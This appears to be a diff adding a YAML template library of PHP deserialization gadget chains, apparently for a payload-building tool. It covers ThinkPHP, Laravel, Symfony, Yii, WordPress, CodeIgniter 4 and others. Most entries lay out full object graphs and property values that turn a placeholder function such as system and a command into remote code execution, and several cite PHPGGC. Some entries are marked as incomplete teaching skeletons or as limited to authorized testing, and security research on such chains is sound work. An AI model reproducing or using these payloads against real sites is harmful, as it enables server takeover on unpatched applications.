@@ -1,0 +1,585 @@
+format: php
+templates:
+  - id: php-thinkphp-request
+    name: ThinkPHP think\Request 链
+    category: full
+    framework: ThinkPHP 5.0.x
+    version: "5.0.24（PHPGGC ThinkPHP RCE2 结构；5.1/6.x 字段不同）"
+    magic: [__destruct, __toString]
+    placeholders: ["{CMD}", "{FUNC}", "{CACHE_HOST}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/ThinkPHP/RCE/2/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/ThinkPHP/RCE/2/gadgets.php"
+    description: >-
+      Windows::__destruct → think\\model\\Pivot → HasOne/Query/Output → Memcached/Memcache →
+      think\\Request。PHPGGC 的 RCE2 教学骨架：实际链字段较多，版本变化时需按目标源码核对。
+      修改 {CMD} 为测试命令、{FUNC} 为函数名后生成；{FUNC} 留空/填写 system 等取决于目标过滤器。
+    notes: 仅用于授权测试；PHPGGC 原链使用 REQUEST 对象与缓存驱动级联，本模板保留了主要节点与占位符。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "think\\process\\pipes\\Windows"
+        props:
+          - name: files
+            visibility: private
+            kind: array
+            value:
+              - {"__ref__": obj2}
+      - id: obj2
+        class: "think\\model\\Pivot"
+        props:
+          - name: append
+            visibility: protected
+            kind: array
+            value: ["getError"]
+          - name: error
+            visibility: protected
+            ref: obj3
+          - name: parent
+            visibility: protected
+            ref: obj5
+          - name: selfRelation
+            visibility: protected
+            kind: bool
+            value: false
+          - name: query
+            visibility: protected
+            ref: obj6
+      - id: obj3
+        class: "think\\model\\relation\\HasOne"
+        props:
+          - name: bindAttr
+            visibility: protected
+            kind: array
+            value: ["no", "123"]
+          - name: query
+            visibility: protected
+            ref: obj6
+          - name: selfRelation
+            visibility: protected
+            kind: bool
+            value: false
+      - id: obj5
+        class: "think\\console\\Output"
+        props:
+          - name: handle
+            visibility: private
+            ref: obj7
+          - name: styles
+            visibility: protected
+            kind: array
+            value: ["getAttr"]
+      - id: obj6
+        class: "think\\db\\Query"
+        props:
+          - name: model
+            visibility: protected
+            ref: obj5
+      - id: obj7
+        class: "think\\session\\driver\\Memcached"
+        props:
+          - name: config
+            visibility: protected
+            kind: map
+            value:
+              host: "{CACHE_HOST}"
+              port: 11211
+              expire: 3600
+              timeout: 0
+              session_name: "HEXENS"
+          - name: handler
+            visibility: protected
+            ref: obj8
+      - id: obj8
+        class: "think\\cache\\driver\\Memcache"
+        props:
+          - name: handler
+            visibility: protected
+            ref: obj9
+          - name: options
+            visibility: protected
+            kind: map
+            value:
+              expire: 0
+              cache_subdir: false
+              prefix: ""
+              path: ""
+              data_compress: false
+          - name: tag
+            visibility: protected
+            kind: bool
+            value: true
+      - id: obj9
+        class: "think\\Request"
+        props:
+          - name: filter
+            visibility: protected
+            kind: string
+            value: "{FUNC}"
+          - name: get
+            visibility: protected
+            kind: map
+            value:
+              "HEXENS<getAttr>no<": "{CMD}"
+
+  - id: php-laravel-pendingbroadcast-faker
+    name: Laravel PendingBroadcast + Faker
+    category: full
+    framework: Laravel / Faker
+    version: "Laravel 5.4.27（PHPGGC Laravel RCE1；不同版本的 PendingBroadcast 字段可能变化）"
+    magic: [__destruct]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Laravel/RCE/1/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Laravel/RCE/1/gadgets.php"
+    description: >-
+      PendingBroadcast::__destruct() 触发 events->dispatch(event)；events 为 Faker\\Generator 时，
+      未定义方法 dispatch 经 __call 进入 formatters['dispatch']。{FUNC} 通常填 system，{CMD} 为测试命令。
+    notes: 需要 laravel/framework 与 fakerphp/faker（旧版 fzaninotto/faker）。此链不依赖 eval。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Illuminate\\Broadcasting\\PendingBroadcast"
+        props:
+          - name: events
+            visibility: protected
+            ref: obj2
+          - name: event
+            visibility: protected
+            kind: string
+            value: "{CMD}"
+      - id: obj2
+        class: "Faker\\Generator"
+        props:
+          - name: formatters
+            visibility: protected
+            kind: map
+            value:
+              dispatch: "{FUNC}"
+
+  - id: php-laravel-pendingbroadcast-mockery
+    name: Laravel PendingBroadcast + Mockery eval
+    category: full
+    framework: Laravel + Mockery
+    version: "Laravel 5.8.30（PHPGGC Laravel RCE5；需 require-dev 的 mockery）"
+    magic: [__destruct, __call]
+    placeholders: ["{PHP_CODE}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Laravel/RCE/5/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Laravel/RCE/5/gadgets.php"
+    description: >-
+      教学骨架：PendingBroadcast::__destruct → Dispatcher::dispatch → Mockery EvalLoader::load 经 eval 执行 code。
+      Mockery 的 MockDefinition 状态字段随版本变化，此模板只保留核心类与占位符，未覆盖全部中间属性。
+    notes: 若目标没有 Mockery 或已修复 __destruct 行为，此链无效；优先使用更简单的 Faker 链。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Illuminate\\Broadcasting\\PendingBroadcast"
+        props:
+          - name: events
+            visibility: protected
+            kind: map
+            value:
+              queueResolver: "{PHP_CODE}"
+          - name: event
+            visibility: protected
+            kind: string
+            value: "<?php {PHP_CODE} exit; ?>"
+
+  - id: php-symfony-tagaware-proxyadapter
+    name: Symfony TagAwareAdapter + ProxyAdapter
+    category: full
+    framework: Symfony Cache
+    version: "3.4.0-34, 4.2.0-11, 4.3.0-7（CVE-2019-18889；PHPGGC Symfony RCE4）"
+    magic: [__destruct]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Symfony/RCE/4/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Symfony/RCE/4/gadgets.php"
+    description: >-
+      TagAwareAdapter::__destruct() 遍历 deferred CacheItem 并向 pool(ProxyAdapter) 提交保存；
+      ProxyAdapter 的 setInnerItem 作为回调被调用，参数来自 CacheItem 的 innerItem。版本越新字段名可能不同。
+    notes: 某些 3.4/4.x 补丁版本会改变 ProxyAdapter 字段，需对照目标版本。PHPGGC 后续 RCE7 是另一个变体。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Symfony\\Component\\Cache\\Adapter\\TagAwareAdapter"
+        props:
+          - name: deferred
+            visibility: private
+            kind: array
+            value:
+              - {"__ref__": obj2}
+          - name: pool
+            visibility: private
+            ref: obj3
+      - id: obj2
+        class: "Symfony\\Component\\Cache\\CacheItem"
+        props:
+          - name: poolHash
+            visibility: protected
+            kind: int
+            value: 1
+          - name: innerItem
+            visibility: protected
+            kind: string
+            value: "{CMD}"
+      - id: obj3
+        class: "Symfony\\Component\\Cache\\Adapter\\ProxyAdapter"
+        props:
+          - name: poolHash
+            visibility: private
+            kind: int
+            value: 1
+          - name: setInnerItem
+            visibility: private
+            kind: string
+            value: "{FUNC}"
+
+  - id: php-yii-cfilecache
+    name: Yii CFileCache + CMapIterator
+    category: full
+    framework: Yii 1.x
+    version: "1.1.20（PHPGGC Yii RCE1；需 allow_url_fopen=On）"
+    magic: [__wakeup, __destruct]
+    placeholders: ["{CMD}", "{FUNC}", "{CACHE_SUFFIX}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Yii/RCE/1/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/Yii/RCE/1/gadgets.php"
+    description: >-
+      CDbCriteria → CMapIterator → CFileCache；利用 data:// 流封装器读取缓存内容并到达序列化/断言触发点。
+      {CACHE_SUFFIX} 由 PHPGGC 生成（';base64,' + base64('9999999999' + {CMD})）；也可在编辑器中改写。
+    notes: 需要 Yii 1.x 的 CFileCache/CMapIterator 类存在（Yii 2 不适用）；allow_url_fopen 必须开启。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "CDbCriteria"
+        props:
+          - name: params
+            visibility: public
+            ref: obj2
+      - id: obj2
+        class: "CMapIterator"
+        props:
+          - name: _d
+            visibility: private
+            ref: obj3
+          - name: _keys
+            visibility: private
+            kind: array
+            value: [0]
+          - name: _key
+            visibility: private
+            kind: int
+            value: 0
+      - id: obj3
+        class: "CFileCache"
+        props:
+          - name: keyPrefix
+            visibility: public
+            kind: string
+            value: ""
+          - name: hashKey
+            visibility: public
+            kind: bool
+            value: false
+          - name: serializer
+            visibility: public
+            kind: map
+            value:
+              1: "{FUNC}"
+          - name: cachePath
+            visibility: public
+            kind: string
+            value: "data:text/"
+          - name: directoryLevel
+            visibility: public
+            kind: int
+            value: 0
+          - name: embedExpiry
+            visibility: public
+            kind: bool
+            value: true
+          - name: cacheFileSuffix
+            visibility: public
+            kind: string
+            value: "{CACHE_SUFFIX}"
+
+  - id: php-wordpress-wp-html-token
+    name: WordPress WP_HTML_Token 链
+    category: full
+    framework: WordPress Core
+    version: "6.4.0–6.4.1（PHPGGC WordPress RCE2）"
+    magic: [__destruct]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/WordPress/RCE/2/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/WordPress/RCE/2/gadgets.php"
+    description: >-
+      WP_HTML_Token::__destruct() 调用 on_destroy 回调并把 bookmark_name 作为参数传入。
+      该链只影响 WordPress 6.4.0–6.4.1；更旧版本可参考 PHPGGC WordPress RCE1（WP_Theme/WP_Block_List 链）。
+    notes: 需要目标加载完整 WordPress 核心；版本不匹配时 WP_HTML_Token 可能不存在或析构行为不同。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "WP_HTML_Token"
+        props:
+          - name: bookmark_name
+            visibility: public
+            kind: string
+            value: "{CMD}"
+          - name: on_destroy
+            visibility: public
+            kind: string
+            value: "{FUNC}"
+
+  - id: php-wordpress-wp-theme-skeleton
+    name: WordPress WP_Theme 经典链（骨架）
+    category: skeleton
+    framework: WordPress Core
+    version: "<= 6.3.1（PHPGGC WordPress RCE1；完整链对象较多）"
+    magic: [__destruct, __toString]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/WordPress/RCE/1/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/WordPress/RCE/1/gadgets.php"
+      - "https://wpscan.com/blog/finding-a-rce-gadget-chain-in-wordpress-core/"
+    description: >-
+      WP_Theme → WP_Block_List → WP_Block_Type_Registry → WP_Theme(parent) →
+      WpOrg\\Requests\\Session/Hooks → call_user_func 的较长链。此处只列出入口与 Session/Hooks，
+      中间类 WpOrg\\Requests\\Hooks、WP_Block_Type_Registry 的嵌套未完整展开，仅作学习骨架。
+    notes: 若要实际使用，请从 PHPGGC 获取完整生成的链或按目标版本补齐所有中间对象；不要直接把本骨架当作可用 payload。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "WP_Theme"
+        props:
+          - name: headers
+            visibility: public
+            kind: map
+            value:
+              Name:
+                blockName: "Parent Theme"
+          - name: parent
+            visibility: public
+            ref: obj2
+      - id: obj2
+        class: "WpOrg\\Requests\\Session"
+        props:
+          - name: url
+            visibility: public
+            kind: string
+            value: "http://p:0"
+          - name: headers
+            visibility: public
+            kind: array
+            value: ["{CMD}"]
+          - name: options
+            visibility: public
+            ref: obj3
+      - id: obj3
+        class: "WpOrg\\Requests\\Hooks"
+        props:
+          - name: hooks
+            visibility: public
+            kind: map
+            value:
+              "requests.before_request":
+                - - "{FUNC}"
+                  - dispatch
+
+  - id: php-typecho-classic-skeleton
+    name: Typecho 经典链（教学骨架）
+    category: skeleton
+    framework: Typecho 1.x
+    version: "Typecho 1.1/1.2 历史链研究方向（非 PHPGGC 内置模板）"
+    magic: [__destruct, __toString]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/typecho/typecho"
+    description: >-
+      Typecho 历史版本出现过由 Typecho\\Db / Widget 等核心类串联的反序列化研究链，但公开细节随版本变化很大，
+      PHPGGC 当前没有 Typecho 专用链。此模板仅保留类名与占位符作为教学骨架，不代表已验证的利用链。
+    notes: 非可用链；请根据具体 Typecho 版本的源码自行审计 __destruct/__toString 入口，或参考该版本的公开安全公告。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Typecho\\Widget\\Helper\\Layout"
+        props:
+          - name: options
+            visibility: protected
+            kind: map
+            value:
+              callback: "{FUNC}"
+              argument: "{CMD}"
+          - name: current
+            visibility: protected
+            ref: obj2
+      - id: obj2
+        class: "Typecho\\Db"
+        props:
+          - name: adapter
+            visibility: protected
+            kind: string
+            value: "{FUNC}"
+
+  - id: php-codeigniter4-redishandler
+    name: CodeIgniter 4 RedisHandler 链
+    category: full
+    framework: CodeIgniter 4
+    version: "4.0.2（PHPGGC CodeIgniter4 RCE1）"
+    magic: [__destruct]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/CodeIgniter4/RCE/1/chain.php"
+      - "https://github.com/ambionics/phpggc/blob/master/gadgetchains/CodeIgniter4/RCE/1/gadgets.php"
+    description: >-
+      RedisHandler::__destruct → MemcachedHandler → Model/Validation → BaseBuilder；
+      Model 的 validationRules 中的 rules 列表携带回调 {FUNC}，lockKey 控制传给回调的参数（{CMD}）。
+    notes: 仅在 CodeIgniter 4.0.2 附近的类结构验证过；较新版本字段与析构逻辑已变化。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "CodeIgniter\\Cache\\Handlers\\RedisHandler"
+        props:
+          - name: redis
+            visibility: protected
+            ref: obj2
+      - id: obj2
+        class: "CodeIgniter\\Session\\Handlers\\MemcachedHandler"
+        props:
+          - name: memcached
+            visibility: protected
+            ref: obj3
+          - name: lockKey
+            visibility: protected
+            kind: string
+            value: "{CMD}"
+      - id: obj3
+        class: "CodeIgniter\\Model"
+        props:
+          - name: builder
+            visibility: protected
+            ref: obj6
+          - name: primaryKey
+            visibility: protected
+            kind: null
+          - name: beforeDelete
+            visibility: protected
+            kind: array
+            value: ["validate"]
+          - name: validation
+            visibility: protected
+            ref: obj4
+          - name: validationRules
+            visibility: protected
+            kind: map
+            value:
+              id:
+                rules:
+                  - "{FUNC}"
+      - id: obj4
+        class: "CodeIgniter\\Validation\\Validation"
+        props:
+          - name: ruleSetFiles
+            visibility: protected
+            kind: array
+            value: ["finfo"]
+      - id: obj6
+        class: "CodeIgniter\\Database\\BaseBuilder"
+        props: []
+
+  - id: php-generic-destruct
+    name: 通用 __destruct 触发链
+    category: skeleton
+    framework: 教学示例（非真实框架）
+    version: "通用骨架"
+    magic: [__destruct, __wakeup]
+    placeholders: ["{CMD}", "{FUNC}"]
+    refs:
+      - "https://www.php.net/manual/en/language.oop5.decon.php"
+      - "https://www.php.net/manual/en/language.oop5.magic.php"
+    description: >-
+      这不是某个框架的真实 gadget，而是用来理解“析构时调用回调”这类链的教学块：
+      Gadget\\Destructor 的 callback/argument 属性，以及 Magic\\Wakeup 的待触发入口。
+    notes: 非真实类名；仅用于演示对象图与魔术方法提示。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "Gadget\\Destructor"
+        props:
+          - name: callback
+            visibility: private
+            kind: string
+            value: "{FUNC}"
+          - name: argument
+            visibility: private
+            kind: string
+            value: "{CMD}"
+      - id: obj2
+        class: "Gadget\\Wakeup"
+        props:
+          - name: handler
+            visibility: protected
+            ref: obj1
+
+  - id: php-yii2-component-skeleton
+    name: Yii 2 yii\base\Component 链（骨架）
+    category: skeleton
+    framework: Yii 2
+    version: "Yii 2.x（yii\\base\\Component 行为随版本变化；教学骨架）"
+    magic: [__get, __set, __call, __isset, __unset, __destruct]
+    placeholders: ["{CMD}", "{EVENT}"]
+    refs:
+      - "https://github.com/yiisoft/yii2/blob/master/framework/base/Component.php"
+      - "https://www.yiiframework.com/doc/guide/2.0/en/concept-events"
+    description: >-
+      Yii 2 的 yii\\base\\Component 通过 __get/__call 将未知访问转发给行为与事件，
+      trigger() 会调用事件处理器。本模板只保留 Component + Event + Behavior 的骨架，
+      用于理解 yii\\base\\Component 相关触发面；PHPGGC 的 Yii RCE1 针对的是 Yii 1 的 CFileCache/CMapIterator。
+    notes: 非可直接使用的利用链。目标应用需同时加载 Yii 2 与存在可控事件/行为配置；请按具体版本审计。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "yii\\base\\Component"
+        props:
+          - name: _events
+            visibility: private
+            kind: map
+            value:
+              "{EVENT}":
+                - {"__ref__": obj2}
+          - name: _behaviors
+            visibility: private
+            kind: array
+            value:
+              - {"__ref__": obj3}
+      - id: obj2
+        class: "yii\\base\\Event"
+        props:
+          - name: name
+            visibility: public
+            kind: string
+            value: "{EVENT}"
+          - name: sender
+            visibility: public
+            ref: obj1
+          - name: handled
+            visibility: public
+            kind: bool
+            value: false
+          - name: data
+            visibility: public
+            kind: string
+            value: "{CMD}"
+      - id: obj3
+        class: "yii\\base\\Behavior"
+        props:
+          - name: owner
+            visibility: public
+            ref: obj1
+          - name: _attachedEvents
+            visibility: private
+            kind: map
+            value:
+              "{EVENT}": "onEvent"
